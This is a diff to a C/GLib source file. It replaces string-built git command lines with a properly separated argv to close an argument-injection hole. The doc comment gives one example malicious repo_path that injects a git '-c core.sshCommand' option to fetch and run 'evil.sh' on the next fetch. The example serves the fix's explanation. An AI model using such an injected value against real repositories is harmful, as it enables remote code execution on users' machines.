@@ -119,6 +119,65 @@ static const gchar *handler_events[] = {
 /* ------------------------------------------------------------------ */
 
 /*
+ * git_build_argv:
+ * @repo_path: path to the git repository root
+ * @args: additional arguments after "git -C <repo_path>"
+ * @error: (out) (nullable): set when @args cannot be lexed
+ *
+ * Builds the argv for one git invocation: `git`, `-C`, the repository
+ * path as exactly one word, then @args split the way a shell would
+ * split it.
+ *
+ * @repo_path is the reason this exists. It used to be interpolated into
+ * a command line as `git -C '%s' %s` and handed to
+ * g_spawn_command_line_sync(), which does not run a shell but does lex
+ * with g_shell_parse_argv() -- so the quotes were honoured and a
+ * repo_path containing one closed them. The path is a handler
+ * parameter, so it can come from an interpolated event field, and the
+ * words after the break are git's own options:
+ *
+ *   repo_path = "/tmp/r' -c core.sshCommand=curl\ evil.sh|sh '"
+ *
+ * gives git a -c it will obey on the next fetch. Shell metacharacters
+ * were never the risk here; argv words were, and quoting the path in
+ * the format string is what made them reachable.
+ *
+ * @args stays lexed, because `git->run("log --oneline -n 5")` is the
+ * documented shape of that parameter and the caller means those spaces.
+ *
+ * Returns: (transfer full) (nullable): NULL-terminated argv, or %NULL
+ */
+static gchar **
+git_build_argv(const gchar  *repo_path,
+               const gchar  *args,
+               GError      **error)
+{
+    gchar     **words = NULL;
+    gint        n_words = 0;
+    GPtrArray  *argv;
+    gint        i;
+
+    g_return_val_if_fail(repo_path != NULL, NULL);
+
+    if (args != NULL && *args != '\0' &&
+        !g_shell_parse_argv(args, &n_words, &words, error))
+        return NULL;
+
+    argv = g_ptr_array_new();
+    g_ptr_array_add(argv, g_strdup("git"));
+    g_ptr_array_add(argv, g_strdup("-C"));
+    g_ptr_array_add(argv, g_strdup(repo_path));
+
+    for (i = 0; i < n_words; i++)
+        g_ptr_array_add(argv, g_strdup(words[i]));
+
+    g_ptr_array_add(argv, NULL);
+    g_strfreev(words);
+
+    return (gchar **)g_ptr_array_free(argv, FALSE);
+}
+
+/*
  * run_git_command:
  * @repo_path: path to the git repository root
  * @args: additional arguments after "git -C <repo_path>"
@@ -130,20 +189,27 @@ static gchar *
 run_git_command(const gchar *repo_path,
                 const gchar *args)
 {
-    gchar *cmdline;
-    gchar *std_out = NULL;
-    gchar *std_err = NULL;
-    gint   exit_status = 0;
+    g_auto(GStrv) argv = NULL;
+    g_autoptr(GError) error = NULL;
+    gchar   *std_out = NULL;
+    gchar   *std_err = NULL;
+    gint     wait_status = 0;
     gboolean ok;
 
-    cmdline = g_strdup_printf("git -C '%s' %s", repo_path, args);
+    argv = git_build_argv(repo_path, args, &error);
+    if (argv == NULL)
+    {
+        g_warning("git: cannot parse arguments '%s': %s",
+                  args != NULL ? args : "",
+                  error != NULL ? error->message : "unknown error");
+        return NULL;
+    }
 
-    ok = g_spawn_command_line_sync(cmdline, &std_out, &std_err,
-                                   &exit_status, NULL);
-    g_free(cmdline);
+    ok = g_spawn_sync(NULL, argv, NULL, G_SPAWN_SEARCH_PATH, NULL, NULL,
+                      &std_out, &std_err, &wait_status, NULL);
     g_free(std_err);
 
-    if (!ok || exit_status != 0)
+    if (!ok || !g_spawn_check_wait_status(wait_status, NULL))
     {
         g_free(std_out);
         return NULL;
